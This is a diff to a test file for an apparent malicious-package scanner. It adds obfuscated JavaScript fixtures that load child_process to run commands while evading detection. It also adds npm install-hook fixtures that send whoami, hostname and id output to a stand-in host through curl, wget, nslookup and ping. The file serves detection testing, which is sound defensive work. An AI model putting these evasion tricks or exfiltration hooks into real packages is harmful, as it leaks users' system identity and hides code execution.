@@ -611,6 +611,10 @@ HIDDEN_LOADS = {
     "array.js": "const a = ['child_process', 'exec'];\nrequire(a[0])[a[1]]('hostname');\n",
     "reverse.js": "require('ssecorp_dlihc'.split('').reverse().join('')).exec('id');\n",
     "replace.js": "require('chXld_process'.replace('X', 'i')).exec('id');\n",
+    "global_main.js": "global.process.mainModule.require('child_process').exec('id');\n",
+    "load.js": ("globalThis.process.mainModule.constructor._load('child_process')"
+                ".exec('id');\n"),
+    "function_body.js": "const r = new Function('return require')();\nr('child_process');\n",
 }
 
 
@@ -626,6 +630,30 @@ def test_process_modules_loaded_in_hidden_ways_are_found(tmp_path):
     [evaluated] = [f for f in report.findings if f.path.endswith("eval.js")
                    and f.rule.id == "BS-PRC-001"]
     assert "in the code passed to eval" in evaluated.via
+
+
+IDENTITY_SENT = {
+    "preinstall": "curl https://example.invalid/$(whoami)/$(hostname)",
+    "install": "hostname | base64 | xargs -I{} wget -q https://example.invalid/{}",
+    "postinstall": "H=$(id); nslookup \"$H.example.invalid\"; ping -c1 $USER.example.invalid",
+}
+
+
+def test_a_hook_that_sends_who_and_where_it_runs_is_high(tmp_path):
+    root = build(tmp_path, {"package.json": package(IDENTITY_SENT)})
+    report = scan([root])
+    found = [f for f in report.findings if f.rule.id == "BS-RC-001"]
+    assert {f.level for f in found} == {Level.HIGH}
+    assert len(found) == 4
+
+
+def test_identity_commands_not_sent_stay_quiet(tmp_path):
+    root = build(tmp_path, {"package.json": package({
+        "preinstall": "whoami && hostname && echo $(uname -m)",
+        "postinstall": "ARCH=$(uname -m); curl -L -o $HOME/b.tgz https://example.invalid/$ARCH",
+        "prepare": "curl -o b.tgz https://example.invalid/bin-$(uname -s)-$(uname -m).tgz",
+    })})
+    assert "BS-RC-001" not in all_ids(scan([root]))
 
 
 def test_node_finds_the_file_a_hook_names_without_its_extension(tmp_path):
